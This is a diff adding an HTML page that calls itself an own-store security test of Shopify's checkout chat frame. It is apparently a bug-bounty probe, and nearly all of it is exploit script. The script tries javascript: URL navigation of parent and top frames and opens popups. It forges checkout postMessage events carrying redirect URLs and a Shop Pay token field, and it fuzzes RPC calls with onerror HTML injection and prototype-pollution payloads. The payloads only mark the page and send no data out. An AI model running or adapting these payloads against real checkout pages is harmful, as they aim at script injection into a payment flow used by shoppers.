@@ -1,0 +1,50 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset=utf-8><title>zq chat host</title>
+<p>Own-store test page for a security check of a checkout chat frame. It reads no personal data.</p>
+<button id=b style="width:180px;height:30px">zq click test</button>
+<script>
+var L=[],H='checkout.shopify.com/app-bridge-checkout',rpc,port,wait={},n=0,T=top,P=parent;
+function log(k,v){L.push([k,v]);}
+function J(i){return "javascript:void(top.document.documentElement.setAttribute('data-zq"+i+"',document.domain))";}
+function t(k,f){var r;try{r=f();r='no error, returned '+(r===null?'null':typeof r);}catch(e){r=e.name+': '+String(e.message).slice(0,160);}log(k,r);}
+addEventListener('message',function(e){
+  if(e.data&&e.data.zqask){T.postMessage({zqlog:L},'*');return;}
+  if(e.data&&e.data.zqrun){window[e.data.zqrun](e.data.a);return;}
+  log('in '+e.origin,JSON.stringify(e.data)+' ports '+e.ports.length);
+  if(e.data&&e.data.eventName==='checkout-web::rpc-host-port'&&e.ports[0]){port=e.ports[0];port.onmessage=function(m){var d=m.data;log('rpc',JSON.stringify(d));};port.start();
+    var mc=new MessageChannel();window.mine=mc.port1;mine.onmessage=function(m){log('relay port',JSON.stringify(m.data));};hs({eventName:'app-bridge-checkout::port-transfer',originalOrigin:location.origin},[mc.port2]);rpcs();}
+});
+function hs(m,p){for(var i=0;i<T.length;i++)try{T[i].postMessage(m,'https://checkout.shopify.com',i===window.hi||window.hi===undefined?(p||[]):[]);}catch(x){log('hs'+i,x.message);}}
+function start(){var f;try{f=T[H];}catch(x){log('named',x.message);}
+  log('named helper frame',String(!!f));
+  if(f){window.hs=function(m,p){f.postMessage(m,'https://checkout.shopify.com',p||[]);};}
+  hs({eventName:'app-bridge-checkout::handshake'});}
+function call(m,a){var id='zq'+(++n);log('call '+id,m+' '+JSON.stringify(a));port.postMessage([0,[id,m,a]]);}
+function rpcs(){var X='1px;}</style><img src=x onerror=top.document.documentElement.setAttribute("data-zqcss",1)>';
+  call('getApi',[]);call('visitor',[]);call('resizeTo',[300,400]);call('resizeTo',[X,X]);call('resizeTo',[NaN,Infinity]);call('resizeTo',[[1],{toString:1}]);
+  call('constructor',[J('c')]);call('__proto__',[]);call('toString',[]);call('navigate',[J('n')]);call('open',[J('o')]);call('trackKeyboardUsage',[{'_@f':'zqf','_@fn':J('f')}]);
+  port.postMessage([5,['zqx','constructor',[J('x')]]]);port.postMessage([0,['zqy','resizeTo',[{'_@f':'zqf2'},1]]]);
+  mine&&mine.postMessage({type:'zq',url:J('m')});}
+function nav(){var fi=[];
+  log('top frames',T.length);
+  t('control: own child frame javascript:',function(){var f=document.createElement('iframe');document.body.appendChild(f);f.contentWindow.location="javascript:void(parent.document.body.setAttribute('data-zqctl','ran'))";setTimeout(function(){log('control result',document.body.getAttribute('data-zqctl'));},500);});
+  t('parent.location=https',function(){P.location='https://xenoids.github.io/?zqnav';});
+  t('parent.location=js',function(){P.location=J(1);});t('parent.location.href=js',function(){P.location.href=J(2);});t('parent.location.replace js',function(){P.location.replace(J(3));});
+  t('top.location=js',function(){T.location=J(4);});t('top.location.replace js',function(){T.location.replace(J(5));});
+  for(var i=0;i<T.length;i++)(function(i){t('top['+i+'].location=js',function(){T[i].location=J('s'+i);});})(i);
+  t('open _parent',function(){return open(J(6),'_parent');});t('open _top',function(){return open(J(7),'_top');});
+  t('open _self',function(){return open(J('self'),'_self');});
+  [H,'zqchat'].concat(window.names||[]).forEach(function(m){t('open name '+m,function(){return open(J(8),m);});});
+  [['_parent',9],['_top',10],[H,11]].forEach(function(x){t('link '+x[0],function(){var a=document.createElement('a');a.href=J(x[1]);a.target=x[0];document.body.appendChild(a);a.click();});
+   t('form '+x[0],function(){var a=document.createElement('form');a.action=J('f'+x[1]);a.target=x[0];document.body.appendChild(a);a.submit();});});
+  t('parent.document',function(){return P.document.body;});t('parent.eval',function(){return P.eval('1');});}
+document.getElementById('b').onclick=function(){log('click','activation '+navigator.userActivation.isActive);
+  t('click open _parent',function(){return open(J('g1'),'_parent');});t('click top.location',function(){T.location=J('g2');});t('click parent.location',function(){P.location=J('g3');});t('click open helper',function(){return open(J('g4'),H);});
+  t('click popup',function(){var w=open('about:blank','zqpop');window.w=w;log('popup doc',w&&w.document.body?'own origin '+w.origin:'none');
+    w.document.write('<script>try{opener.top.location='+JSON.stringify(J('p1'))+';r="no error"}catch(e){r=e.name}try{opener.parent.location='+JSON.stringify(J('p2'))+';r+=", no error"}catch(e){r+=", "+e.name}opener.log("popup nav",r)<\/script>');w.close();});};
+function forge(){var j=J('m'),M='<img src=x onerror=top.document.documentElement.setAttribute("data-zqhtml",1)>';
+ [{type:'redirect_url_on_complete',postSignInUrl:j,redirectUrl:j,shop_pay_access_token:'zq'},'shopify_pay:'+JSON.stringify({action:'completed',redirectUrl:j,email:M,height:M}),{type:'OFFSITE_RETURN',redirectUrl:j},{type:'3ds_completed',url:j},{type:'hsa_survey_completed',url:j},{action:'iovation_sandbox_fingerprint',payload:M},{type:'shopify:dev-canvas:connect',version:1},{type:'shopify:checkout-editor:mixed-signals:port'},{_ecp:'2025-10',data:j},{jsonrpc:'2.0',id:'1',method:'ec.ready',result:{url:j}},'shopify_sandboxed_message:'+JSON.stringify({id:'1',action:'click',body:j}),{eventName:'app-bridge-checkout::handshake',originalOrigin:location.origin},{eventName:'checkout-web::rpc-host-port',originalOrigin:j},{type:'error',code:'context_code_required'},{type:'navigate',url:j,href:j}].forEach(function(m,i){t('forge '+i,function(){var c=new MessageChannel();T.postMessage(m,'*');T.postMessage(m,'*',[c.port1]);P.postMessage(m,'*');});});}
+function go(a){location=a;}
+function size(){call('resizeTo',[300,400]);}
+start();
+</script>
